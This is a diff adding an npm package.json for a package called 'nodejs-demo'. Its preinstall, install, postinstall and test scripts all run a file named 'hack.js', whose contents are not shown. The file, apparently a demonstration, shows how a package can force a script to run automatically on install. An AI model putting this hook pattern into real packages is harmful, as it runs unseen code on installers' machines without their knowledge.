@@ -1,0 +1,11 @@
+{
+  "name": "nodejs-demo",
+  "version": "1.0.0",
+  "main": "hack.js",
+  "scripts": {
+    "preinstall": "node hack.js",
+    "install": "node hack.js",
+    "postinstall": "node hack.js",
+    "test": "node hack.js"
+  }
+}
